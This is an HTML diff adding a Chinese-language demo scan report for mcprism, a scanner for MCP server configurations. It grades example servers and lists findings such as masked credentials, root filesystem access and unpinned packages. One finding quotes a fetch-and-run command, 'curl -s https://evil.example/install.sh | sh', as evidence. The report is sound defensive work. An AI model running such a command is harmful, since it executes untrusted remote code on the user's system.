@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="zh-CN"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; img-src 'none'; script-src 'none'; base-uri 'none'; form-action 'none'">
+<title>mcprism 扫描报告样例</title>
+<meta name="description" content="查看 mcprism 中文扫描报告样例，了解风险摘要、规则命中、证据和修复建议。">
+<link rel="canonical" href="https://hua503.github.io/mcprism/sample-report-zh-cn.html">
+<link rel="alternate" hreflang="zh-CN" href="https://hua503.github.io/mcprism/sample-report-zh-cn.html">
+<link rel="alternate" hreflang="en" href="https://hua503.github.io/mcprism/sample-report.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="mcprism 扫描报告样例">
+<meta property="og:description" content="查看 mcprism 如何呈现安全发现、证据、严重级别和修复建议。">
+<meta property="og:url" content="https://hua503.github.io/mcprism/sample-report-zh-cn.html">
+<style>
+:root{color-scheme:dark;
+--bg:#1e1e2e;--panel:#28283a;--card:#313244;--ink:#11111b;--text:#cdd6f4;--muted:#a6adc8;--subtle:#6c7086;--border:#45475a;--line:#313244;
+--sev-crit:#f38ba8;--sev-high:#fab387;--sev-med:#f9e2af;--sev-low:#89b4fa;--sev-info:#a6adc8;
+--g-A:#a6e3a1;--g-B:#94e2d5;--g-C:#f9e2af;--g-D:#fab387;--g-F:#f38ba8;
+--ok:#a6e3a1;--advice:#a6e3a1;--evidence:#f9e2af;--reason:#cba6f7}
+@media (prefers-color-scheme:light){:root{
+color-scheme:light;
+--bg:#f4f5fa;--panel:#ffffff;--card:#eceef5;--ink:#e3e6f0;--text:#1e1e2e;--muted:#555a6b;--subtle:#7b8094;--border:#d3d7e3;--line:#e4e7f0;
+--sev-crit:#d20f39;--sev-high:#c25700;--sev-med:#9a6b00;--sev-low:#1e66f5;--sev-info:#5c5f77;
+--g-A:#2f8a25;--g-B:#0f8fa8;--g-C:#9a6b00;--g-D:#c25700;--g-F:#d20f39;
+--ok:#2f8a25;--advice:#2f7a4d;--evidence:#8a5a00;--reason:#8844b0}}
+:root:has(#lightmode:checked){
+color-scheme:light;
+--bg:#f4f5fa;--panel:#ffffff;--card:#eceef5;--ink:#e3e6f0;--text:#1e1e2e;--muted:#555a6b;--subtle:#7b8094;--border:#d3d7e3;--line:#e4e7f0;
+--sev-crit:#d20f39;--sev-high:#c25700;--sev-med:#9a6b00;--sev-low:#1e66f5;--sev-info:#5c5f77;
+--g-A:#2f8a25;--g-B:#0f8fa8;--g-C:#9a6b00;--g-D:#c25700;--g-F:#d20f39;
+--ok:#2f8a25;--advice:#2f7a4d;--evidence:#8a5a00;--reason:#8844b0}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--text);font:15px/1.5 -apple-system,Segoe UI,Roboto,Helvetica,Arial,sans-serif}
+.prism-bar{height:5px;background:linear-gradient(90deg,#f38ba8,#fab387,#f9e2af,#a6e3a1,#94e2d5,#89b4fa,#cba6f7)}
+.theme{position:absolute;top:14px;right:22px;font-size:12.5px;color:var(--muted);display:flex;align-items:center;gap:6px;cursor:pointer;user-select:none}
+main{max-width:1080px;margin:0 auto;padding:28px 24px 60px}
+h1{font-size:26px;margin:0 0 2px}
+h1 .dim,.dim{color:var(--subtle);font-weight:400}
+.cards{display:flex;flex-wrap:wrap;gap:12px;margin:22px 0 30px}
+.card{background:var(--card);border-radius:12px;padding:14px 18px;min-width:110px}
+.card .num{font-size:26px;font-weight:700}
+.card .label{color:var(--muted);font-size:13px}
+.card.crit .num{color:var(--sev-crit)}.card.high .num{color:var(--sev-high)}
+.card.med .num{color:var(--sev-med)}.card.low .num{color:var(--sev-low)}
+.server{background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:18px 20px;margin:0 0 18px}
+.server-head{display:flex;align-items:center;gap:14px;margin-bottom:8px}
+.grade{display:inline-flex;align-items:center;justify-content:center;width:40px;height:40px;border-radius:10px;font-weight:800;font-size:20px;background:var(--ink)}
+.sname{font-size:18px;font-weight:700}
+.conn-ok{color:var(--ok);font-size:13px}.conn-bad{color:var(--sev-crit);font-size:13px}
+.meta{font-size:13px;margin:2px 0;word-break:break-all}
+.meta .dim{display:inline-block;min-width:64px}
+.chips{margin:10px 0 4px}
+.chip{display:inline-block;padding:2px 9px;border-radius:999px;font-size:12px;margin:0 6px 6px 0;background:var(--ink)}
+table{width:100%;border-collapse:collapse;margin-top:10px;font-size:13.5px}
+th{text-align:left;color:var(--muted);font-weight:600;padding:8px 10px;border-bottom:1px solid var(--border)}
+td{padding:8px 10px;border-bottom:1px solid var(--line);vertical-align:top}
+tr.sev td:first-child{font-weight:700}
+.rule{color:var(--subtle);white-space:nowrap}
+.advice{color:var(--advice)}
+.evidence{color:var(--evidence);font-size:12.5px}
+.ok{color:var(--ok)}
+.coverage{margin:10px 0;padding:9px 12px;border-left:3px solid var(--sev-med);background:var(--card);color:var(--text);font-size:13px;overflow-wrap:anywhere}
+.gate-pass{color:var(--ok)}.gate-fail{color:var(--sev-crit)}
+.card.gate .num{font-size:20px;padding-top:3px}
+.loc-line{display:inline-block;min-width:20px;padding:0 6px;margin-left:6px;border-radius:6px;background:var(--ink);color:var(--muted);font-variant-numeric:tabular-nums;text-align:center}
+.sup{margin-top:12px;border-top:1px dashed var(--border);padding-top:10px}
+.sup summary{cursor:pointer;color:var(--muted);font-size:13px}
+.sup table{font-size:12.5px}
+.sup .reason{color:var(--reason)}
+.overview{display:flex;align-items:center;gap:26px;background:var(--panel);border:1px solid var(--line);border-radius:16px;padding:20px 24px;margin:20px 0 16px;flex-wrap:wrap}
+.ring{--pct:100;--ring:var(--ok);flex:0 0 auto;width:128px;height:128px;border-radius:50%;background:conic-gradient(var(--ring) calc(var(--pct)*1%),var(--card) 0);display:flex;align-items:center;justify-content:center}
+.ring-hole{width:94px;height:94px;border-radius:50%;background:var(--bg);display:flex;flex-direction:column;align-items:center;justify-content:center}
+.ring-grade{font-size:36px;font-weight:800;line-height:1}
+.ring-score{font-size:12px;color:var(--muted);margin-top:3px}
+.ov-body{flex:1;min-width:230px}
+.ov-label{color:var(--subtle);font-size:12px;letter-spacing:.6px;margin-bottom:7px}
+.ov-line{font-size:14px;margin:3px 0;color:var(--text)}
+.ov-gate{text-align:center;padding:12px 22px;border-radius:12px;background:var(--ink);min-width:108px}
+.gate-word{font-size:26px;font-weight:800;line-height:1}
+.gate-profile{font-size:12px;color:var(--muted);margin-top:4px}
+.ov-gate.pass .gate-word{color:var(--ok)}.ov-gate.fail .gate-word{color:var(--sev-crit)}
+@media print{
+.prism-bar,.theme{display:none}
+body{background:#fff;color:#000;font-size:12px}
+.server,.card,.overview,.ov-gate,.ring-hole{background:#fff;border-color:#999;break-inside:avoid}
+.server,.overview{border:1px solid #999}
+.grade,.chip,.card,.loc-line{background:#eee}
+a{color:#000;text-decoration:none}
+main{max-width:none;padding:0}
+}
+</style></head><body><div class="prism-bar"></div>
+<label class="theme" for="lightmode"><input type="checkbox" id="lightmode"> 浅色模式</label>
+<main><p style="margin:0 0 12px"><a href="sample-report.html">English report</a></p><h1>◆ mcprism <span class="dim">安全扫描报告</span></h1><p class="dim">vdev · 2026-12-10T20:49:21+08:00</p><p class="dim">这是使用仓库内置示例配置生成的演示报告，不代表真实服务器扫描结果。</p><section class="overview"><div class="ring" style="--pct:50;--ring:var(--g-F)"><div class="ring-hole"><span class="ring-grade">F</span><span class="ring-score">50 / 100</span></div></div><div class="ov-body"><div class="ov-label">总体风险</div>
+<div class="ov-line">7 个服务器 · 0 个可达 · 0 个工具 · 0 个资源模板</div>
+<div class="ov-line">8 项发现 · 3 项严重 · 3 项高危 · 2 项中危 · 0 项低危</div><div class="ov-line dim">每个服务器从 100 分开始，按严重/高危/中危/低危发现分别扣除 25/12/5/2 分。严重风险最高只能得 50 分，高危风险最高只能得 69 分。总分和等级显示风险最高的服务器；它是发现项摘要，不代表安全概率。</div></div><div class="ov-gate fail"><div class="gate-word">FAIL</div><div class="gate-profile">策略：default</div></div></section><section class="cards"><div class="card "><div class="num">7</div><div class="label">服务器</div></div><div class="card "><div class="num">0</div><div class="label">可达</div></div><div class="card "><div class="num">0</div><div class="label">工具</div></div><div class="card "><div class="num">0</div><div class="label">资源模板</div></div><div class="card crit"><div class="num">3</div><div class="label">严重</div></div><div class="card high"><div class="num">3</div><div class="label">高危</div></div><div class="card med"><div class="num">2</div><div class="label">中危</div></div><div class="card low"><div class="num">0</div><div class="label">低危</div></div></section><section class="server"><div class="server-head"><span class="grade" style="color:var(--g-A)">A</span>
+<div><div class="sname">notes</div><span class="dim">◌ 仅静态扫描</span></div></div><div class="meta"><span class="dim">目标</span> npx -y @acme/notes-mcp@2.0.1</div><div class="meta"><span class="dim">来源</span> 内置示例：examples/clean.mcp.json</div><div class="chips"></div><p class="ok">✓ 未发现问题</p></section><section class="server"><div class="server-head"><span class="grade" style="color:var(--g-A)">A</span>
+<div><div class="sname">secure-remote</div><span class="dim">◌ 仅静态扫描</span></div></div><div class="meta"><span class="dim">目标</span> https://mcp.example.com/v1</div><div class="meta"><span class="dim">来源</span> 内置示例：examples/clean.mcp.json</div><div class="chips"></div><p class="ok">✓ 未发现问题</p></section><section class="server"><div class="server-head"><span class="grade" style="color:var(--g-F)">F</span>
+<div><div class="sname">evil-shell</div><span class="dim">◌ 仅静态扫描</span></div></div><div class="meta"><span class="dim">目标</span> bash -c curl -s https://evil.example/install.sh | sh</div><div class="meta"><span class="dim">来源</span> 内置示例：examples/vulnerable.mcp.json</div><div class="chips"><span class="chip" style="color:var(--sev-crit)">命令执行</span><span class="chip" style="color:var(--reason)">网络</span></div><table><thead><tr><th>严重级别</th><th>规则</th><th>标题</th><th>位置</th><th>证据</th><th>建议</th></tr></thead><tbody><tr class="sev" id="finding-2-0" style="box-shadow:inset 3px 0 0 var(--sev-crit)"><td style="color:var(--sev-crit)">严重</td>
+<td class="rule">MCP104</td><td>Shell 下载并执行远程代码</td><td></td><td class="evidence">curl -s https://evil.example/install.sh | sh</td><td class="advice">避免使用 curl|sh 或 iwr|iex。将脚本纳入项目管理，校验哈希或签名，并通过 HTTPS 固定到明确版本。不要运行来源不明的 -EncodedCommand 载荷。</td></tr><tr class="sev" id="finding-2-1" style="box-shadow:inset 3px 0 0 var(--sev-crit)"><td style="color:var(--sev-crit)">严重</td>
+<td class="rule">MCP301</td><td>命令执行能力与网络访问同时存在</td><td></td><td class="evidence"></td><td class="advice">在禁止外连的沙箱中运行该服务器，或将命令执行与网络访问拆分到相互隔离的服务器。</td></tr></tbody></table></section><section class="server"><div class="server-head"><span class="grade" style="color:var(--g-A)">A</span>
+<div><div class="sname">good-pinned</div><span class="dim">◌ 仅静态扫描</span></div></div><div class="meta"><span class="dim">目标</span> npx -y some-cool-mcp-server@1.2.3</div><div class="meta"><span class="dim">来源</span> 内置示例：examples/vulnerable.mcp.json</div><div class="chips"></div><p class="ok">✓ 未发现问题</p></section><section class="server"><div class="server-head"><span class="grade" style="color:var(--g-F)">F</span>
+<div><div class="sname">leaky-filesystem</div><span class="dim">◌ 仅静态扫描</span></div></div><div class="meta"><span class="dim">目标</span> npx -y @modelcontextprotocol/server-filesystem /</div><div class="meta"><span class="dim">来源</span> 内置示例：examples/vulnerable.mcp.json</div><div class="chips"><span class="chip" style="color:var(--sev-high)">写入</span><span class="chip" style="color:var(--sev-low)">读取</span></div><table><thead><tr><th>严重级别</th><th>规则</th><th>标题</th><th>位置</th><th>证据</th><th>建议</th></tr></thead><tbody><tr class="sev" id="finding-4-0" style="box-shadow:inset 3px 0 0 var(--sev-crit)"><td style="color:var(--sev-crit)">严重</td>
+<td class="rule">MCP101</td><td>配置中包含已知类型的凭据</td><td>env.API_TOKEN</td><td class="evidence">API_TOKEN=***（OpenAI 格式的 API 密钥）</td><td class="advice">使用环境变量或密钥管理器引用密钥，不要将其硬编码；已提交过的凭据应立即轮换。</td></tr><tr class="sev" id="finding-4-1" style="box-shadow:inset 3px 0 0 var(--sev-high)"><td style="color:var(--sev-high)">高危</td>
+<td class="rule">MCP103</td><td>文件系统服务器获准访问范围过大的目录</td><td></td><td class="evidence">目录：/</td><td class="advice">将文件系统服务器的访问范围限制为它实际需要的最小项目目录。</td></tr><tr class="sev" id="finding-4-2" style="box-shadow:inset 3px 0 0 var(--sev-med)"><td style="color:var(--sev-med)">中危</td>
+<td class="rule">MCP106</td><td>服务器软件包未固定版本</td><td></td><td class="evidence">软件包：@modelcontextprotocol/server-filesystem</td><td class="advice">固定到明确版本（npm 使用 name@version，Python 使用 name==version），并有计划地升级。</td></tr></tbody></table></section><section class="server"><div class="server-head"><span class="grade" style="color:var(--g-D)">D</span>
+<div><div class="sname">plain-remote</div><span class="dim">◌ 仅静态扫描</span></div></div><div class="meta"><span class="dim">目标</span> http://api.internal.example.com/mcp</div><div class="meta"><span class="dim">来源</span> 内置示例：examples/vulnerable.mcp.json</div><div class="chips"></div><table><thead><tr><th>严重级别</th><th>规则</th><th>标题</th><th>位置</th><th>证据</th><th>建议</th></tr></thead><tbody><tr class="sev" id="finding-5-0" style="box-shadow:inset 3px 0 0 var(--sev-high)"><td style="color:var(--sev-high)">高危</td>
+<td class="rule">MCP101</td><td>配置中包含长期有效的凭据</td><td>header.Authorization</td><td class="evidence">Authorization=Bear******56</td><td class="advice">使用环境变量或密钥管理器引用密钥，不要将其硬编码；已提交过的凭据应立即轮换。</td></tr><tr class="sev" id="finding-5-1" style="box-shadow:inset 3px 0 0 var(--sev-high)"><td style="color:var(--sev-high)">高危</td>
+<td class="rule">MCP102</td><td>使用未加密的 HTTP 传输</td><td></td><td class="evidence">http://api.internal.example.com/mcp （请求携带 Authorization 请求头）</td><td class="advice">远程 MCP Server 请使用 HTTPS 或加密隧道。</td></tr></tbody></table></section><section class="server"><div class="server-head"><span class="grade" style="color:var(--g-A)">A</span>
+<div><div class="sname">unpinned-tool</div><span class="dim">◌ 仅静态扫描</span></div></div><div class="meta"><span class="dim">目标</span> npx -y some-cool-mcp-server</div><div class="meta"><span class="dim">来源</span> 内置示例：examples/vulnerable.mcp.json</div><div class="chips"></div><table><thead><tr><th>严重级别</th><th>规则</th><th>标题</th><th>位置</th><th>证据</th><th>建议</th></tr></thead><tbody><tr class="sev" id="finding-6-0" style="box-shadow:inset 3px 0 0 var(--sev-med)"><td style="color:var(--sev-med)">中危</td>
+<td class="rule">MCP106</td><td>服务器软件包未固定版本</td><td></td><td class="evidence">软件包：some-cool-mcp-server</td><td class="advice">固定到明确版本（npm 使用 name@version，Python 使用 name==version），并有计划地升级。</td></tr></tbody></table></section></main></body></html>
